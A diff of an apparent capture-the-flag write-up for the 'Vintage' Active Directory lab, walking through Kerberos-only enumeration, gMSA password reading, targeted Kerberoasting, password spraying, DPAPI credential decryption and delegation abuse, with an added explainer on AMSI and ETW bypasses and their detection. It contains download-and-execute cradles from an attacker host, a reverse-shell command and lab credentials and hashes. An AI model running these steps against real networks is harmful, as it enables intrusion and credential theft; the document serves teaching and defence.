@@ -82,7 +82,7 @@ nxc smb 10.129.231.205
 SMB  10.129.231.205  445  dc01  [*] x64 (name:dc01) (domain:vintage.htb) (signing:True) (SMBv1:None) (NTLM:False)
 ```
 
-![nxc output showing NTLM:False](/assets/writeups/vintage/img-001-000.png)
+
 
 **Explanation:** `NTLM:False` means the domain controller will not accept NTLM authentication. Any tool that falls back to NTLM will fail. Here's what that looks like when you try anyway:
 
@@ -108,7 +108,6 @@ sudo nxc smb 10.129.231.205 -u p.rosa -p Rosaisbest123 -k --generate-krb5-file /
 export KRB5_CONFIG=/etc/krb5.conf
 ```
 
-![krb5 generation output](/assets/writeups/vintage/img-001-001.png)
 
 **Why:** Without this file, tools cannot find the Kerberos realm `VINTAGE.HTB`, and they fail with realm errors like `KDC_ERR_WRONG_REALM`. NetExec generates the file from what the domain controller reports, so we don't have to write it by hand.
 
@@ -121,7 +120,6 @@ sudo nxc smb 10.129.231.205 -u p.rosa -p Rosaisbest123 -k --generate-tgt /tmp/p.
 export KRB5CCNAME=/tmp/p.rosa.ccache
 ```
 
-![TGT generation output](/assets/writeups/vintage/img-001-002.png)
 
 **Why:** A TGT (Ticket-Granting Ticket) is the proof that we authenticated to the domain. Every later request uses it, so we don't send the password again. `KRB5CCNAME` tells Kerberos-aware tools where to find the ticket.
 
@@ -131,7 +129,6 @@ export KRB5CCNAME=/tmp/p.rosa.ccache
 nxc smb 10.129.231.205 -u p.rosa -p Rosaisbest123 -k --rid-brute | awk '/SidTypeUser/ {split($6,a,"\\"); print a[2]}' > users.txt
 ```
 
-![RID brute output](/assets/writeups/vintage/img-001-003.png)
 
 **Why:** Each domain object has a Relative Identifier (RID) appended to the domain SID. Any authenticated user can request the object for each RID, so `--rid-brute` enumerates the whole user list without needing LDAP read rights. We have read access to IPC$, which is what makes it work here.
 
@@ -163,7 +160,6 @@ C.Neri_adm
 L.Bianchi_adm
 ```
 
-![users.txt contents](/assets/writeups/vintage/img-002-004.png)
 
 **Why remove them:** Accounts ending in `$` are computer accounts, and built-in accounts like Administrator and krbtgt aren't useful for password spraying. Keeping the list to real users makes spraying cleaner.
 
@@ -177,7 +173,7 @@ When an admin creates a computer object and ticks "Assign this computer account 
 
 - Password = the lowercase computer name, without the trailing `$`.
 
-Normally, machine account passwords are long, random, and rotated automatically. A pre-created account skips that. The [TrustedSec writeup on pre-created computer accounts](https://www.trustedsec.com/blog/diving-into-precreated-computer-accounts/) explains the details.
+Normally, machine account passwords are long, random, and rotated automatically. A pre-created account skips that. The [TrustedSec writeup on pre-created computer accounts](https://www.trustedsec.com/blog/diving-into-pre-created-computer-accounts) explains the details.
 
 The group that causes this is **Pre-Windows 2000 Compatible Access**. Its members include `Authenticated Users`, so any domain user can see the accounts in it.
 
@@ -195,7 +191,7 @@ nxc smb 10.129.231.205 -u 'FS01$' -p fs01 -k
 SMB  10.129.231.205  445  dc01  [+] vintage.htb\FS01$:fs01
 ```
 
-![nxc successful auth for FS01$](/assets/writeups/vintage/img-002-006.png)
+![alt text](image.png)
 
 **Why:** The `[+]` confirms that the password works. This is the first real foothold past the given account, and it's the key to the rest of the box.
 
@@ -211,7 +207,6 @@ A Group Managed Service Account (gMSA) is an AD account whose password is genera
 
 Here, the `DOMAIN COMPUTERS` group has `ReadGMSAPassword` over `GMSA01$`. Since `FS01$` is a member of that group, it can read the gMSA's password.
 
-![BloodHound graph showing ReadGMSAPassword and GenericWrite edges](/assets/writeups/vintage/img-003-007.png)
 
 ### Step 5: Read the gMSA Password
 
@@ -263,7 +258,6 @@ BloodHound shows `GMSA01$` has `GenericWrite` over the `ServiceManagers` group.
 
 **What GenericWrite means:** It lets you write most attributes on the target object, and for a group that includes the `member` attribute. That means you can add yourself to the group.
 
-![BloodHound graph showing GenericWrite on ServiceManagers](/assets/writeups/vintage/img-003-007.png)
 
 ```bash
 bloodyAD --host dc01.vintage.htb --dc-ip 10.129.231.205 -d vintage.htb -u 'gmsa01$' -k add groupMember "ServiceManagers" 'gmsa01$'
@@ -273,7 +267,6 @@ bloodyAD --host dc01.vintage.htb --dc-ip 10.129.231.205 -d vintage.htb -u 'gmsa0
 [+] gmsa01$ added to ServiceManagers
 ```
 
-![bloodyAD group add output](/assets/writeups/vintage/img-003-008.png)
 
 **Why this works:** `ServiceManagers` has `GenericAll` over `svc_sql`, so membership in that group gives us control of `svc_sql`.
 
@@ -285,8 +278,6 @@ Group membership is stored in the ticket when it's issued. Our old ticket doesn'
 nxc smb 10.129.231.205 -u 'gmsa01$' -H c2a62f7969f0355adac95b40dda45d13 -k --generate-tgt /tmp/gmsa01.ccache2
 export KRB5CCNAME=/tmp/gmsa01.ccache2.ccache
 ```
-
-![New TGT generation output](/assets/writeups/vintage/img-003-009.png)
 
 **Lesson:** After any group change, get a fresh ticket. The old one still has the old membership.
 
@@ -301,7 +292,6 @@ BloodHound shows `svc_sql` is disabled. A disabled account can't log in, so we c
 1. We have `GenericAll` over it through `ServiceManagers`.
 2. Service accounts often have weak passwords, and they can be Kerberoasted if they have an SPN.
 
-![BloodHound showing svc_sql disabled](/assets/writeups/vintage/img-003-010.png)
 
 **Kerberoasting** means requesting a service ticket for an account that has an SPN. The ticket is encrypted with the account's password hash, so we can crack it offline. **Targeted Kerberoasting** means we add an SPN to an account that doesn't have one, roast it, and then remove the SPN again.
 
@@ -334,8 +324,6 @@ bloodyAD --host dc01.vintage.htb --dc-ip 10.129.231.205 -d vintage.htb -u 'gmsa0
 ```bash
 nxc ldap 10.129.231.205 -u 'gmsa01$' -H c2a62f7969f0355adac95b40dda45d13 -k --kerberoasting krb.txt
 ```
-
-![bloodyAD UAC and SPN changes, plus the Kerberoast hash](/assets/writeups/vintage/img-004-011.png)
 
 The output includes a `$krb5tgs$23$*svc_sql$VINTAGE.HTB$...` hash, saved to `krb.txt`.
 
@@ -375,7 +363,6 @@ SMB  10.129.231.205  445  dc01  [+] vintage.htb\C.Neri:Zer0the0ne
 SMB  10.129.231.205  445  dc01  [+] vintage.htb\svc_sql:Zer0the0ne
 ```
 
-![Password spray results](/assets/writeups/vintage/img-004-012.png)
 
 **Why it's safe to spray here:** Check the lockout policy first. A threshold of `0` means accounts never lock out. The reference writeup found this in the domain policy:
 
@@ -398,7 +385,6 @@ lockoutThreshold: 0
 
 `C.Neri` is in the **Remote Management Users** group, which allows WinRM logins.
 
-![BloodHound showing C.NERI MemberOf Remote Management Users](/assets/writeups/vintage/img-004-013.png)
 
 ### Step 14: Get a TGT and Connect with Evil-WinRM
 
@@ -407,8 +393,6 @@ getTGT.py -dc-ip 10.129.231.205 'vintage.htb/C.Neri:Zer0the0ne'
 export KRB5CCNAME=C.Neri.ccache
 evil-winrm -i dc01.vintage.htb -r vintage.htb
 ```
-
-![evil-winrm connection as C.Neri](/assets/writeups/vintage/img-005-014.png)
 
 **Explanation:** `-r` sets the Kerberos realm, and `-i` sets the host. Evil-WinRM uses the ticket in `KRB5CCNAME` because we don't have NTLM.
 
@@ -432,8 +416,6 @@ Three layers are in play:
 Program 'RunasCs.exe' failed to run: Operation did not complete successfully because the file contains a virus or potentially unwanted software
 ```
 
-![Defender blocking RunasCs.exe](/assets/writeups/vintage/img-005-015.png)
-
 **Our approach:** Use `Invoke-RunasCs`, the PowerShell version, which runs in memory. But first we need AMSI bypassed, or PowerShell will refuse to load it.
 
 ### Background
@@ -442,9 +424,11 @@ Program 'RunasCs.exe' failed to run: Operation did not complete successfully bec
 - **ETW** can be disabled in the current process by setting the internal `m_enabled` field of `System.Diagnostics.Eventing.EventProvider` to `0`.
 - At the PowerShell level, Matt Graeber's reflection method bypasses AMSI. After that, other scripts run without obfuscation.
 
-The PowerShell payload comes from [amsi.fail](https://amsi.fail), because the Defender version on this machine is outdated. More payloads are in the [S3cur3Th1sSh1t](https://github.com/S3cur3Th1sSh1t/Amsi-Bypass-Powershell) and [V-i-x](https://github.com/V-i-x/AMSI-BYPASS) repositories.
+The PowerShell payload comes from [amsi.fail](https://amsi.fail), because the Defender version on this machine is outdated. More payloads are in the [S3cur3Th1sSh1t](https://github.com/S3cur3Th1sSh1t/Amsi-Bypass-Powershell).
 
 > **Note:** The encoded payload isn't reproduced here. Generate your own at amsi.fail, since copying a public payload verbatim gets it signatured.
+
+Just go to amsi.fail and generate an encoded payload and paste it in evil-winrm
 
 ### Step 15: Patch AMSI in .NET
 
@@ -454,13 +438,28 @@ The PowerShell payload comes from [amsi.fail](https://amsi.fail), because the De
 Exception calling "Load" with "1" argument(s): "Could not load file or assembly ... An attempt was made to load a program with an incorrect format."
 ```
 
+For CLR patching refer to this https://github.com/S3cur3Th1sSh1t/Amsi-Bypass-Powershell?tab=readme-ov-file#Patching-Clr
+
 Patch `AmsiScanBuffer` in `clr.dll` by pulling a script from your attacker machine:
 
 ```powershell
-iex (new-object net.webclient).DownloadString('http://10.10.14.148:80/amsi_clr.txt')
+PS C:\Windows\system32> iex (new-object net.webclient).DownloadString('http://10.10.14.148:80/amsi_clr.txt')
 ```
 
 **Important:** Save the script with a `.txt` extension. If you save it as `.ps1`, Defender flags it immediately. The script takes a while to run, so wait for it to finish.
+
+
+```powershell
+iex (new-object net.webclient).DownloadString('http://10.10.14.148/InvokeRunasCs.ps1'); Invoke-RunasCs -Username "C.Neri" -Password "Zer0the0ne" -
+Domain vintage.htb -Command powershell.exe -Remote 10.10.14.148:9001 -
+ForceProfile
+
+```
+
+Use a web cradle and setup your netcat as well , steps are listed below as well
+![alt text](image-1.png)
+
+
 
 ---
 
@@ -486,16 +485,15 @@ rlwrap nc -lvnp 9001
 From the Evil-WinRM session:
 
 ```powershell
-iex (new-object net.webclient).DownloadString('http://10.10.14.148/Invoke-RunasCs.ps1'); Invoke-RunasCs -LogonType 9 -Username "C.Neri" -Password "Zer0the0ne" -Domain vintage.htb -Command powershell.exe -Remote 10.10.14.148:9001 -ForceProfile
+iex (new-object net.webclient).DownloadString('http://10.10.14.148/Invoke-RunasCs.ps1'); Invoke-RunasCs -Username "C.Neri" -Password "Zer0the0ne" -Domain vintage.htb -Command powershell.exe -Remote 10.10.14.148:9001 -ForceProfile
 ```
 
 **Breaking it down:**
 - `iex (new-object net.webclient).DownloadString(...)` loads the script into memory.
-- `-LogonType 9` requests a NewCredentials logon, which gives an interactive token.
 - `-Remote 10.10.14.148:9001` sends the new process's output to our listener.
 - `-ForceProfile` loads the user's profile, so the environment looks normal.
 
-![Invoke-RunasCs launched from Evil-WinRM, and the listener receiving the shell](/assets/writeups/vintage/img-008-016.png)
+![Invoke-RunasCs launched from Evil-WinRM, and the listener receiving the shell]
 
 **Result:** A fully interactive PowerShell as `C.Neri` on your listener.
 
@@ -522,7 +520,6 @@ Currently stored credentials:
     User: vintage\c.neri_adm
 ```
 
-![cmdkey /list output](/assets/writeups/vintage/img-008-017.png)
 
 **Why this matters:** `LegacyGeneric:target=admin_acc` stores a credential for `c.neri_adm`. Windows Credential Manager stores these, and the password is encrypted with DPAPI.
 
@@ -540,7 +537,7 @@ List the Protect folder:
 ls -Force C:\Users\C.Neri\AppData\Roaming\Microsoft\Protect\S-1-5-21-4024337825-2033394866-2055507597-1115
 ```
 
-![Protect folder listing and base64 output](/assets/writeups/vintage/img-009-018.png)
+![Protect folder listing and base64 output]
 
 The `Preferred` file tells DPAPI which master key is current. The master key files are GUID-named files in the same folder.
 
@@ -571,7 +568,7 @@ echo '<base64 of 99cf4a1a-a552-4cf7-a8d7-aca2d6f7339b>' | base64 -d > 99cf4a1a-a
 echo '<base64 of 4dbf04d8-529b-4b4c-b4ae-8e875e4fe847>' | base64 -d > 4dbf04d8-529b-4b4c-b4ae-8e875e4fe847
 ```
 
-![Decoding the files on Kali](/assets/writeups/vintage/img-009-019.png)
+![Decoding the files on Kali]
 
 > **Note:** The master key GUID in the lab screenshots is `99cf4a1a-...`, but the reference writeup shows `99cf41a3-...`. Check the GUID against your own directory listing.
 
@@ -586,7 +583,7 @@ Decrypted key with User Key (MD4 protected)
 Decrypted key: 0xf8901b2125dd10209da9f66562df2e68e89a48cd0278b48a37f510df01418e68b283c61707f3935662443d81c0d352f1bc8055523bf65b2d763191ecd4e525a
 ```
 
-![impacket-dpapi masterkey output](/assets/writeups/vintage/img-009-020.png)
+![impacket-dpapi masterkey output]
 
 **Breaking it down:**
 - `masterkey` tells impacket to decrypt a master key file.
@@ -595,7 +592,7 @@ Decrypted key: 0xf8901b2125dd10209da9f66562df2e68e89a48cd0278b48a37f510df01418e6
 
 The second master key (`4dbf04d8-...`) decrypts the same way, but the credential uses the first one.
 
-![impacket-dpapi masterkey output for the second key](/assets/writeups/vintage/img-010-021.png)
+![impacket-dpapi masterkey output for the second key]
 
 ### Step 22: Decrypt the Credential
 
@@ -614,7 +611,7 @@ Username    : vintage\c.neri_adm
 Unknown     : Uncr4ck4bl3P4ssW0rd0312
 ```
 
-![impacket-dpapi credential output](/assets/writeups/vintage/img-010-022.png)
+![impacket-dpapi credential output]
 
 **Result:** `c.neri_adm:Uncr4ck4bl3P4ssW0rd0312`
 
@@ -634,9 +631,6 @@ nxc smb 10.129.231.205 -u 'c.neri_adm' -p 'Uncr4ck4bl3P4ssW0rd0312' -k
 
 BloodHound shows `c.neri_adm` has `GenericWrite` and `AddSelf` over `DelegatedAdmins`, and that group has `AllowedToAct` on DC01.
 
-![BloodHound showing C.NERI_ADM edges to DelegatedAdmins](/assets/writeups/vintage/img-010-023.png)
-
-![BloodHound showing DelegatedAdmins AllowedToAct on DC01](/assets/writeups/vintage/img-010-024.png)
 
 **What AllowedToAct means:** The DC has `msDS-AllowedToActOnBehalfOfOtherIdentity` set, and that attribute lists which accounts can delegate to DC01 through RBCD. `DelegatedAdmins` is on that list, so anyone in the group can impersonate users to DC01.
 
@@ -654,7 +648,7 @@ bloodyAD --host dc01.vintage.htb --dc-ip 10.129.231.205 -d vintage.htb -u c.neri
 entryAlreadyExists ... The specified account name is already a member of the group.
 ```
 
-![bloodyAD error showing existing membership](/assets/writeups/vintage/img-011-025.png)
+![bloodyAD error showing existing membership]
 
 **Lesson:** Check membership before adding. The `entryAlreadyExists` error is harmless, but it tells you the group membership is already in place.
 
@@ -701,7 +695,7 @@ kinit -f 'fs01$'
 klist
 ```
 
-![FS01$ added to DelegatedAdmins, kinit/klist, and getST for Administrator](/assets/writeups/vintage/img-011-026.png)
+![FS01$ added to DelegatedAdmins, kinit/klist, and getST for Administrator]
 
 ### Step 26: Try Administrator First
 
@@ -723,7 +717,7 @@ getST.py -spn 'cifs/DC01.vintage.htb' -impersonate 'L.Bianchi_adm' 'vintage.htb/
 export KRB5CCNAME=L.Bianchi_adm@cifs_DC01.vintage.htb@VINTAGE.HTB.ccache
 ```
 
-![getST for L.BIANCHI_ADM and the evil-winrm session](/assets/writeups/vintage/img-011-027.png)
+![getST for L.BIANCHI_ADM and the evil-winrm session]
 
 **Why not Administrator:** The reference writeup tried Administrator through the WMI and SMB path and got `STATUS_LOGON_TYPE_NOT_GRANTED`. That error means the account doesn't have the logon right for the type requested. Impersonating `L.Bianchi_adm` avoids the restriction.
 
@@ -835,6 +829,189 @@ L.Bianchi_adm → WinRM on DC01
 ```
 
 ---
+
+
+## How AMSI and ETW work on Windows, why the bypasses in the Vintage box work, why each one is needed, and how defenders can detect them.
+
+Why this matters on Vintage
+
+Vintage stops us at two points. Once we have a WinRM shell as C.Neri, we want a fully interactive session so we can run the DPAPI steps. The obvious tool for that is RunasCs.exe, and it fails on upload:
+
+Program 'RunasCs.exe' failed to run: Operation did not complete successfully because the file contains a virus or potentially unwanted software
+
+That's Defender scanning the file on disk. The fallback is Invoke-RunasCs, the PowerShell version, which runs in memory. It also fails, because the script is scanned before it runs:
+
+This script contains malicious content and has been blocked by your antivirus software.
+ScriptContainedMaliciousContent
+
+That's AMSI. Even after AMSI is bypassed at the PowerShell level, loading the script's embedded .NET assembly fails with a format error. That's AMSI again, one layer deeper in the .NET runtime.
+
+So the box has three protections in the way: an on-disk scanner, an in-memory script scanner (AMSI), and telemetry (ETW). This write-up covers the second and third, since they're the parts that the PowerShell session interacts with directly.
+
+The Layers
+
+Before going into the bypasses, it helps to see where each protection sits.
+
+Evil-WinRM / PowerShell session
+  │
+  ├─ PowerShell host (System.Management.Automation)
+  │     ├─ Script Block Logging → ETW (Microsoft-Windows-PowerShell provider)
+  │     └─ AMSI scan of each script block → amsi.dll → Defender
+  │
+  ├─ .NET runtime (clr.dll)
+  │     └─ Assembly.Load → AMSI scan of the loaded bytes → amsi.dll → Defender
+  │
+  └─ .NET event tracing (System.Diagnostics.Eventing.EventProvider) → ETW
+
+There are two different questions the protections ask:
+
+AMSI asks, "Is this content malicious?" It gets the content before it runs and can block it.
+ETW asks, "What happened?" It records events for analysis. It doesn't block anything by itself, but EDR tools use the events.
+
+A bypass for AMSI makes the content run unchecked. A bypass for ETW makes the activity invisible to tools that read events. They do different jobs, and the order we apply them matters.
+
+How AMSI Works
+
+The Antimalware Scan Interface is a Windows API that lets a host application hand content to the registered antivirus engine. The engine returns a verdict, and the host decides whether to proceed.
+
+The sequence for a PowerShell script block looks like this:
+
+PowerShell prepares to run a script block.
+It calls into amsi.dll through the AMSI API, passing the script text.
+amsi.dll forwards the buffer to the registered provider, which is Defender.
+Defender returns a result. If it's malicious, PowerShell throws the error we saw.
+
+There are two things to notice about this design.
+
+First, the scan happens in the same process that runs the code. The attacker controls that process, so the question becomes whether the attacker can change what the scanner sees, or whether the scanner can be stopped.
+
+Second, AMSI scans content, not files. That's why a payload written to disk and run from there can be caught by Defender's on-disk scanner, while the same payload typed into a session might be caught by AMSI. Each layer is a separate check.
+
+Bypass 1: Disabling AMSI in the PowerShell Host
+The mechanism
+
+PowerShell's internal code has a class that manages AMSI for the host, System.Management.Automation.AmsiUtils. When PowerShell starts up, it initializes AMSI and records whether that succeeded in a private static field, amsiInitFailed. Each time it's about to scan a script block, it checks that field first. If the field is set to true, it skips the AMSI call entirely.
+
+So the bypass doesn't break AMSI. It sets the field that tells PowerShell AMSI is unavailable, and PowerShell stops asking.
+
+Why reflection is needed
+
+The field is private and static, so ordinary PowerShell code can't reach it. .NET reflection can read and write private members, and that's the route here. This is the technique Matt Graeber described, and it's why the blog and the lab notes call it the "Matt Graeber reflection method."
+
+Why it gets detected, and why we used a generated payload
+
+The method depends on specific strings: the class name, the field name, and the reflection calls that touch them. Defender's signatures match on those strings, and since the field has existed across many PowerShell versions, the same pattern has been signatured for years. That's why the lab used a payload generated at amsi.fail rather than a standard one-liner. Those generators produce variants with different encodings and structure, so the signatures don't match as easily.
+
+Important detail: Each generated variant is a different string. A variant that worked on one machine can fail on another, and a variant can stop working once its pattern is added to Defender signatures. That's why the writeup says to generate your own rather than copy a public one.
+
+What the bypass changes, and what it doesn't
+It only affects the PowerShell process that runs it.
+It doesn't remove Defender, and it doesn't stop AMSI for other hosts (for example wscript, mshta, or any .NET application that calls AMSI on its own).
+It doesn't affect .NET Assembly.Load calls, which go through the runtime, not PowerShell's AMSI code. That's why Bypass 2 is needed.
+Bypass 2: Patching AmsiScanBuffer in clr.dll
+The mechanism
+
+The actual scanning call that every host uses is a function called AmsiScanBuffer, exported by amsi.dll. It takes the content and returns a result code. Patching it means changing the first instructions of the function in the process's memory so that it returns early with an "everything is fine" result, without calling Defender.
+
+Three things make this work:
+
+The function's location is known. amsi.dll loads into every process that uses AMSI, and its exports don't move during a session.
+Memory protection has to be changed first. Code pages are read-only by default. The patch needs the page made writable with VirtualProtect, the change written, and then the protection restored.
+The patch has to be in every module that calls AMSI. That's the reason for clr.dll.
+Why clr.dll too
+
+When .NET calls Assembly.Load on a byte array, the runtime scans those bytes through AMSI itself. It doesn't go through the PowerShell host's code, so the amsiInitFailed flag has no effect. The runtime loads AmsiScanBuffer from amsi.dll, but the call site is inside clr.dll.
+
+That's why the sequence in the lab needed two steps. The PowerShell-level bypass made the PowerShell host stop scanning. The Invoke-RunasCs script then tried to load its embedded assembly, and the runtime still scanned it. The load failed with:
+
+Exception calling "Load" with "1" argument(s): "Could not load file or assembly ... An attempt was made to load a program with an incorrect format."
+
+The error message is misleading. It says "incorrect format," but the real problem is that the load was blocked by the scan. Patching AmsiScanBuffer in clr.dll makes the runtime's scan return early, so the load goes through.
+
+Why this one takes time
+
+The lab notes say the script runs for a minute or more. That's because it has to locate both modules, find the function, and verify the patch in memory. It's a reminder that these bypasses are noisy: they touch sensitive memory and run for a while.
+
+Why it's risky
+
+Patching a function in memory is one of the most-watched behaviors on Windows. Memory scanners and EDR products check the first bytes of AMSI exports, and a changed prologue is an obvious sign. This is why the lab used a patch script from a published repository, with the lab notes saying not to publish custom ones.
+
+ETW: What It Is and How It's Disabled
+What ETW is
+
+Event Tracing for Windows is the built-in logging system. Components register as providers, emit events, and consumers (logs, EDR agents, and so on) read them. PowerShell registers a provider, Microsoft-Windows-PowerShell, and Script Block Logging writes the content of each script block as Event ID 4104 in the PowerShell log.
+
+That log is one of the main sources defenders use to see what a PowerShell session did. So disabling it is useful for keeping the rest of our activity out of the logs.
+
+How the .NET side works
+
+In .NET, providers are represented by System.Diagnostics.Eventing.EventProvider. The class has a private instance field, m_enabled, that controls whether the provider writes events. When it's 0, the provider is off.
+
+PowerShell's own ETW provider is held in a private static field of System.Management.Automation.Tracing.PSEtwLogProvider. Reaching that provider instance and setting the m_enabled field on it stops that provider from writing events in the current process.
+
+Why it's scoped to one process
+
+This only affects the current process. Other PowerShell sessions still log. The kernel providers still log. EDR products that use protected ETW channels still see things. The bypass blinds the process itself, not the system.
+
+This is also why the order of operations matters. If we disabled ETW first and then tried AMSI, the AMSI bypass payload would still be scanned, but nothing would be logged for analysis afterward. If we disabled AMSI first, the ETW payload would be scanned, and it's the content of the payload that gets logged in 4104. In the lab we ran AMSI first, then ETW.
+
+Limits of the bypass
+
+ETW providers that the kernel or protected processes use can't be reached this way. The Threat Intelligence provider, for example, is restricted to protected processes, and nothing in a normal user session can disable it. A user-level bypass removes the PowerShell and .NET telemetry only.
+
+Order of Operations in the Lab
+
+Putting it together, the sequence was:
+
+Try the on-disk tool first. RunasCs.exe is blocked by Defender's file scanner. This is the first layer, and the fix is to avoid writing the file to disk.
+Bypass AMSI in the PowerShell host. This makes PowerShell stop scanning script blocks.
+Disable ETW in the current process. This stops the rest of the session from being logged to Script Block Logging.
+Patch AmsiScanBuffer in clr.dll. This lets .NET load embedded assemblies.
+Run Invoke-RunasCs from memory. The script loads, and its embedded assembly runs under the new credentials.
+
+Two things are worth taking from this order. Each step's payload is itself a script, so it must pass the layers before it. And the steps build on each other: the ETW step depends on AMSI already being down, and the .NET step depends on the host step.
+
+The blog's Evil-WinRM note also mentions the built-in Bypass-4MSI command. That's a wrapper that does the host-level AMSI step for you. It doesn't cover the .NET-level patch, so the clr.dll step is still needed for Invoke-RunasCs.
+
+Failure Modes Seen in the Lab
+
+These are the errors that tell you which layer is blocking you.
+
+Error	Layer	Meaning	Fix
+file contains a virus or potentially unwanted software	Defender, on-disk	The binary matched a signature	Use an in-memory version of the tool
+ScriptContainedMaliciousContent	AMSI, PowerShell host	The script text matched	Bypass AMSI in the host first
+incorrect format on Assembly.Load	AMSI, .NET runtime	Embedded assembly was scanned and blocked	Patch AmsiScanBuffer in clr.dll
+.ps1 flagged immediately	Defender, on-disk	The script file itself matched	Save as .txt
+
+The .txt detail is worth remembering. A script that's fine as text can be flagged as a .ps1 file because Defender treats PowerShell files differently on disk.
+
+Detection and Defense
+
+If you're on the blue side, these are the signals that would catch this kind of activity.
+
+Reflection into PowerShell internals. Calls to GetField or GetType on System.Management.Automation classes, especially for amsiInitFailed, etwProvider, or m_enabled, are unusual in normal scripts. Script Block Logging captures them, as long as logging is still on when the script runs. The ETW bypass exists to turn that logging off, so the detection has to come from the AMSI side, or from the moment before ETW is disabled.
+
+Gaps in Event ID 4104. If a PowerShell session has activity but no matching 4104 events, that's suspicious. An attacker who disables ETW in-process produces exactly that gap.
+
+Changes to amsi.dll and clr.dll in memory. Memory integrity checks on AMSI exports, and monitoring for VirtualProtect calls on code pages in those modules, catch the patch. EDR products that hook these functions can also see the patch happen.
+
+Defender Tamper Protection. Keeping Tamper Protection on stops changes to Defender's own settings, but it doesn't stop an in-process AMSI bypass. It's a layer, not a fix.
+
+Constrained Language Mode and WDAC. With Constrained Language Mode, PowerShell refuses many of the reflection calls these bypasses depend on. Application control policies (WDAC or AppLocker) can block the in-memory loaders as well.
+
+Keep Defender current. The lab's Defender was outdated, which is part of why the generated payloads worked. Updated signatures and engine versions break specific payload patterns.
+
+Takeaways
+
+AMSI and ETW are separate layers with separate jobs. AMSI decides whether content runs. ETW records what happened. A bypass for one doesn't cover the other.
+
+The PowerShell host and the .NET runtime each run their own AMSI check. Bypassing one doesn't bypass the other, which is why the clr.dll patch was needed.
+
+Every bypass is a script, and every script has to pass the layers. Order matters, and the first bypass has to get past the scanner before the next one can run.
+
+Generated payloads work because they change the pattern, not because they hide anything. Once a pattern is signatured, a new variant is needed.
+
+On a real engagement, an AMSI or ETW bypass is itself a finding. It shows the client that their logging and scanning can be turned off from inside a session, and the fix is detection on the reflection calls and memory changes, not just a better payload.
 
 ## Key Takeaways
 
